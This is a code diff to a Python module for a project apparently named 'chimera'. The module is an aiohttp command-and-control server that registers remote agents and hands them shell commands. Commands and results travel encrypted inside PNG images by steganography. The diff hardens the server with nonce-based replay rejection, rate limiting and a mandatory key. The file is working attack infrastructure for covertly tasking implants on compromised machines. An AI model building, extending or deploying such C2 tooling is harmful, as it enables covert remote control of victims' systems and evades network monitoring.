@@ -1,15 +1,9 @@
-"""aiohttp-based C2 HTTP server for agent communication.
-
-Runs as a background asyncio task alongside the Textual event loop.
-All agent communication uses PNG images carrying steganographic payloads.
-"""
-
 from __future__ import annotations
 
-import asyncio
 import io
 import json
 import logging
+import time
 from pathlib import Path
 from typing import Any, Callable, Coroutine, Optional
 
@@ -17,35 +11,52 @@ from aiohttp import web
 from PIL import Image
 
 from chimera import crypto, stego
+from chimera.config import ServerConfig
 from chimera.database import Database
+from chimera.middleware import NonceCache, RateLimiter, rate_limit_middleware, request_logging_middleware
+from chimera.protocol import Envelope, MessageType, parse_legacy_or_v1, validate_timestamp
 
 logger = logging.getLogger("chimera.http")
 
-# Shared encryption key (in production this would be injected securely)
-_KEY: bytes = b""
 CARRIER_PATH = Path(__file__).resolve().parent.parent.parent / "assets" / "carrier.png"
-
 
 EventCallback = Callable[[str, dict[str, Any]], Coroutine[Any, Any, None]]
 
 
 class C2Server:
-    """Lightweight HTTP server for agent beacon/tasking."""
-
     def __init__(
         self,
         db: Database,
         host: str = "0.0.0.0",
         port: int = 8443,
-        key: Optional[bytes] = None,
+        key: bytes = b"",
+        config: ServerConfig | None = None,
         on_event: Optional[EventCallback] = None,
     ) -> None:
+        if not key:
+            raise ValueError("Encryption key is required — set CHIMERA_KEY environment variable")
+
         self.db = db
         self.host = host
         self.port = port
-        self.key = key or crypto.generate_key()
+        self.key = key
+        self._config = config
         self._on_event = on_event
-        self._app = web.Application()
+
+        replay_window = config.replay_window_s if config else 30
+        nonce_cache_size = config.nonce_cache_size if config else 10000
+        rate_limit_rps = config.rate_limit_rps if config else 60.0
+
+        self._nonce_cache = NonceCache(max_size=nonce_cache_size)
+        self._replay_window_s = replay_window
+        self._rate_limiter = RateLimiter(rps=rate_limit_rps)
+        self._carrier: Image.Image | None = None
+
+        middlewares = [
+            request_logging_middleware(),
+            rate_limit_middleware(self._rate_limiter),
+        ]
+        self._app = web.Application(middlewares=middlewares)
         self._runner: Optional[web.AppRunner] = None
         self._setup_routes()
 
@@ -61,15 +72,45 @@ class C2Server:
             except Exception:
                 logger.exception("Event callback error")
 
-    # ── Route handlers ───────────────────────────────────────────────
+    def _get_carrier(self) -> Image.Image:
+        if self._carrier is None:
+            self._carrier = _load_carrier()
+        return self._carrier.copy()
+
+    def _check_replay(self, nonce: str, timestamp_ms: int) -> Optional[web.Response]:
+        if not nonce:
+            return None
+
+        if not validate_timestamp(timestamp_ms, self._replay_window_s):
+            return web.Response(status=403, text="Request timestamp outside allowed window")
+
+        if self._nonce_cache.seen(nonce):
+            return web.Response(status=403, text="Duplicate nonce — replay rejected")
+
+        self._nonce_cache.add(nonce)
+        self._nonce_cache.evict_expired(self._replay_window_s)
+        return None
+
+    def _decrypt_and_parse(self, encrypted: bytes) -> tuple[dict[str, Any], str, int]:
+        decrypted = crypto.decrypt(encrypted, self.key)
+        version, payload, nonce = parse_legacy_or_v1(decrypted)
+        timestamp_ms = 0
+        if version >= 1:
+            raw = json.loads(decrypted)
+            timestamp_ms = raw.get("ts", 0)
+        return payload, nonce, timestamp_ms
 
     async def _handle_beacon(self, request: web.Request) -> web.Response:
-        """Agent check-in.  Body is a PNG with embedded JSON heartbeat."""
         try:
             body = await request.read()
             img = Image.open(io.BytesIO(body))
             encrypted = stego.extract(img)
-            payload = json.loads(crypto.decrypt(encrypted, self.key))
+
+            payload, nonce, timestamp_ms = self._decrypt_and_parse(encrypted)
+
+            replay_err = self._check_replay(nonce, timestamp_ms)
+            if replay_err:
+                return replay_err
 
             agent_id = payload["id"]
             hostname = payload.get("hostname", "unknown")
@@ -77,7 +118,7 @@ class C2Server:
             os_info = payload.get("os", "unknown")
 
             existing = await self.db.get_agent(agent_id)
-            agent = await self.db.register_agent(agent_id, hostname, ip, os_info)
+            await self.db.register_agent(agent_id, hostname, ip, os_info)
 
             if existing is None:
                 await self._emit("new_session", {
@@ -96,21 +137,22 @@ class C2Server:
             return web.Response(status=400, text=str(exc))
 
     async def _handle_task(self, request: web.Request) -> web.Response:
-        """Return the next pending command embedded in a carrier image."""
         agent_id = request.match_info["agent_id"]
         await self.db.update_heartbeat(agent_id)
 
         cmd = await self.db.pop_command(agent_id)
         if cmd is None:
-            # No pending command — return a 204
             return web.Response(status=204)
 
         cmd_id, command = cmd
-        task_payload = json.dumps({"cmd_id": cmd_id, "command": command}).encode()
-        encrypted = crypto.encrypt(task_payload, self.key)
 
-        # Embed into carrier image
-        carrier = _load_carrier()
+        envelope = Envelope.create(
+            msg_type=MessageType.TASK,
+            payload={"cmd_id": cmd_id, "command": command},
+        )
+        encrypted = crypto.encrypt(envelope.to_bytes(), self.key)
+
+        carrier = self._get_carrier()
         stego_img = stego.embed(carrier, encrypted)
 
         buf = io.BytesIO()
@@ -129,13 +171,17 @@ class C2Server:
         )
 
     async def _handle_result(self, request: web.Request) -> web.Response:
-        """Receive command output from an agent (stego PNG)."""
         agent_id = request.match_info["agent_id"]
         try:
             body = await request.read()
             img = Image.open(io.BytesIO(body))
             encrypted = stego.extract(img)
-            payload = json.loads(crypto.decrypt(encrypted, self.key))
+
+            payload, nonce, timestamp_ms = self._decrypt_and_parse(encrypted)
+
+            replay_err = self._check_replay(nonce, timestamp_ms)
+            if replay_err:
+                return replay_err
 
             cmd_id = payload["cmd_id"]
             output = payload.get("output", "")
@@ -155,9 +201,8 @@ class C2Server:
             logger.exception("Result receive error")
             return web.Response(status=400, text=str(exc))
 
-    # ── Lifecycle ────────────────────────────────────────────────────
-
     async def start(self) -> None:
+        self._carrier = _load_carrier()
         self._runner = web.AppRunner(self._app)
         await self._runner.setup()
         site = web.TCPSite(self._runner, self.host, self.port)
@@ -170,10 +215,8 @@ class C2Server:
 
 
 def _load_carrier() -> Image.Image:
-    """Load or generate a default carrier image."""
     if CARRIER_PATH.exists():
         return Image.open(CARRIER_PATH).convert("RGB")
-    # Generate a 512x512 gradient as fallback
     img = Image.new("RGB", (512, 512))
     pixels = []
     for y in range(512):
@@ -188,7 +231,6 @@ def _load_carrier() -> Image.Image:
 
 
 def generate_carrier_image(path: Path = CARRIER_PATH) -> None:
-    """Generate a default carrier image and save it to disk."""
     path.parent.mkdir(parents=True, exist_ok=True)
     img = _load_carrier()
     img.save(path, "PNG")
